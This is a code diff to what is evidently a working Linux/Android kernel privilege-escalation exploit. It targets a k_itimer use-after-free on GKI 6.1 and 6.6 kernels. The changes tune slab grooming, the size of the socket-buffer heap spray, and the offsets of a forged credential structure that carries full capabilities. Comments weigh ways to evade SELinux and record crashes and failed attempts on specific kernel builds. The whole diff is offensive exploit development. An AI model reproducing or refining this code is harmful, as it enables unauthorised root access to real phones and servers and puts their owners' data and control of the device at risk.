@@ -10,20 +10,30 @@
 #define TR "/sys/kernel/tracing"
 #define CPU_TRIG 2
 #define NTIMERS 4096
-#define VICTIM_IDX 2048
+/* The stale timerqueue node must live in the first object of its slab so the
+ * exec/free empties the whole page into the buddy allocator.  6.1/6.6 GKI
+ * k_itimer is 0x108 bytes, giving 31 objects per order-1 slab; 2046 = 31*66
+ * (the 6.6.118 port missed 3/3 plants from a misaligned index). */
+#define VICTIM_IDX 2046
 #define PREFILL_TIMERS 4096
+/* Timers freed per plant (5 slabs of 31) before the spray is released: the
+ * frees push SLUB nr_partial past min_partial so the empty victim slab is
+ * discarded to the buddy allocator instead of lingering on the partial list. */
+#define PREFILL_BATCH 155
 #define VMA_COUNT 50000
 #define HELPER_STACK (1 << 20)
 #define LOCKERS 3
 #define PAGE 4096UL
 #define SOCKBUF 8192
+/* Per-thread skb writes for the reclaim burst: one uninterrupted run, no
+ * inter-write sleep (the 12000x50us phased cadence panics on 6.1.145). */
+#define SPRAY_WRITES 56000
 
-/* cred_jar: sizeof(struct cred) and the kmem_cache_alloc bytes_alloc. */
+/* Fake-credential geometry is profile-driven (6.1 atomic_t usage puts caps at
+ * 0x28/security at 0x78; 6.6 atomic_long_t usage shifts both by 8). */
+#define CRED_NODE_OFF 0x78ULL       /* timerqueue node inside k_itimer */
+#define FAKE_EGID_FSUID 0xffffffff00000000ULL
 
-#define SELINUX_BLOB_OFF 0x0ULL
-/* SECSID_NULL: fake cred security blob carries SID 0.  The kernel SID (1)
- * cannot write the report pipe under enforcing; test whether unlabeled SID 0
- * bypasses the AVC check without a global selinux_state write. */
 #define SELINUX_SID_KERNEL 1U
 
 #define CHILD_HELLO 0x52445931
@@ -32,8 +42,6 @@
 
 #define SPRAY_THREADS 8
 #define SPRAY_SOCKS 2048
-#define SPRAY_PRE 2000
-#define SPRAY_POST 10000
 
 /* Runtime device facts; the route/backend fills these from the profile. */
 struct ptimer_state
@@ -53,8 +61,19 @@ struct ptimer_state
     unsigned long long init_ucounts_off;
     unsigned long long init_groups_off;
     unsigned long long fullcap;
+    unsigned long long cred_uid_off;
+    unsigned long long cred_caps_off;
+    unsigned long long cred_security_off;
+    unsigned long long cred_user_off;
+    unsigned long long cred_user_ns_off;
+    unsigned long long cred_ucounts_off;
+    unsigned long long cred_groups_off;
+    unsigned long long fake_tsec_off;
+    unsigned long long selinux_blob_off;
+    unsigned long long sys_exit_tp_funcs_off;
     unsigned char *raw;
     unsigned long long last_plant;
+    unsigned prefill_freed;
 
     _Atomic int go, stop, locker_started, locker_cpu;
     _Atomic int exec_tid, target_tgid;
